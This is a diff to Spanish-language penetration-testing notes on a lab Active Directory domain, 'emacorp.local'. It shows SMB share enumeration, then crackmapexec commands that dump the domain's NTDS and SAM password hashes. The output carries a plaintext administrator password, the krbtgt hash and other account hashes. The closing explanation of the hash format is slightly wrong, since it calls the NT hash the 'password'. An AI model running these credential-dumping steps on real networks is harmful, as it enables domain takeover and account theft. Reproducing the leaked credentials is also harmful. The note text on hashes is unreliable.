@@ -95,7 +95,7 @@ $krb5asrep$23$bk2@EMACORP.LOCAL:2a269c5445628fb59a0d046bb052a18e$361d2f4b7a6fe39
 Abusando de SMB mal configurado
 Podemos acceder a por smb  para listar su configuracion
 smbclient //192.168.19.134/bk -U 'bk' --password=
-mbclient -L  //192.168.19.134/bk/ -U 'bk' --password='Hypercube_9701'
+mbclient -L  //192.168.19.134/bk/ -U 'bk' --password=''
 
         Sharename       Type      Comment
         ---------       ----      -------
@@ -128,4 +128,40 @@ IP: 192.168.19.134:445      Name: emacorp.local             Status: Authenticate
         NETLOGON                                                READ ONLY       Recurso compartido del servidor de inicio de sesión 
         SYSVOL                                                  READ ONLY       Recurso compartido del servidor de inicio de sesión 
 opr Closed 1 connections                                                                        
+#########################################################################################################################################################
+──(root㉿kali)-[/home/kali/kerbrute]
+└─# crackmapexec smb 192.168.19.134 -u 'Administrador' -p '' --ntds vss
+SMB         192.168.19.134  445    DC-EMACORP       [*] Windows 10 / Server 2019 Build 17763 x64 (name:DC-EMACORP) (domain:emacorp.local) (signing:True) (SMBv1:False)
+SMB         192.168.19.134  445    DC-EMACORP       [+] emacorp.local\Administrador:Valencia.2024 (Pwn3d!)
+
+[*] completed: 100.00% (1/1)
+
+SMB         192.168.19.134  445    DC-EMACORP       [-] SMB SessionError: code: 0xc0000034 - STATUS_OBJECT_NAME_NOT_FOUND - The object name is not found.
+SMB         192.168.19.134  445    DC-EMACORP       [+] Dumping the NTDS, this could take a while so go grab a redbull...
+SMB         192.168.19.134  445    DC-EMACORP       Administrador:500:aad3b435b51404eeaad3b435b51404ee:ed4b7a3f13843ec6cd7a901feeca2d0a:::
+SMB         192.168.19.134  445    DC-EMACORP       Invitado:501:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::
+SMB         192.168.19.134  445    DC-EMACORP       krbtgt:502:aad3b435b51404eeaad3b435b51404ee:a581df4fe9b1e13910e770e38bf04536:::
+SMB         192.168.19.134  445    DC-EMACORP       emacorp.local\bk:1104:aad3b435b51404eeaad3b435b51404ee:2978f7b94e8e2799c6834eaad4d74a5f:::
+SMB         192.168.19.134  445    DC-EMACORP       emacorp.local\bk2:1105:aad3b435b51404eeaad3b435b51404ee:2978f7b94e8e2799c6834eaad4d74a5f:::
+SMB         192.168.19.134  445    DC-EMACORP       DC-EMACORP$:1000:aad3b435b51404eeaad3b435b51404ee:69fc0c98fcededc7ca9643bd04a7cabd:::
+SMB         192.168.19.134  445    DC-EMACORP       PC-BK$:1106:aad3b435b51404eeaad3b435b51404ee:8b1515f7550aebb4ad84fd3ff7368edb:::
+SMB         192.168.19.134  445    DC-EMACORP       CLIENTE1$:1107:aad3b435b51404eeaad3b435b51404ee:d4d0051c0b8a555030ff9f5a1183f3dc:::
+SMB         192.168.19.134  445    DC-EMACORP       [+] Dumped 8 NTDS hashes to /root/.cme/logs/DC-EMACORP_192.168.19.134_2025-10-22_065842.ntds of which 5 were added to the database
+
+┌──(root㉿kali)-[/home/kali/kerbrute]
+└─# crackmapexec smb 192.168.19.134 -u 'Administrador' -p '' --sam
+SMB         192.168.19.134  445    DC-EMACORP       [*] Windows 10 / Server 2019 Build 17763 x64 (name:DC-EMACORP) (domain:emacorp.local) (signing:True) (SMBv1:False)
+SMB         192.168.19.134  445    DC-EMACORP       [+] emacorp.local\Administrador:Valencia.2024 (Pwn3d!)
+SMB         192.168.19.134  445    DC-EMACORP       [+] Dumping SAM hashes
+SMB         192.168.19.134  445    DC-EMACORP       Administrador:500:aad3b435b51404eeaad3b435b51404ee:2978f7b94e8e2799c6834eaad4d74a5f:::
+SMB         192.168.19.134  445    DC-EMACORP       Invitado:501:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::
+SMB         192.168.19.134  445    DC-EMACORP       DefaultAccount:503:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::
+SMB         192.168.19.134  445    DC-EMACORP       [+] Added 3 SAM hashes to the database
+
+Administrador: user
+500: id de user
+aad3b435b51404eeaad3b435b51404ee: tipo de hash
+2978f7b94e8e2799c6834eaad4d74a5f: password
+
+
 
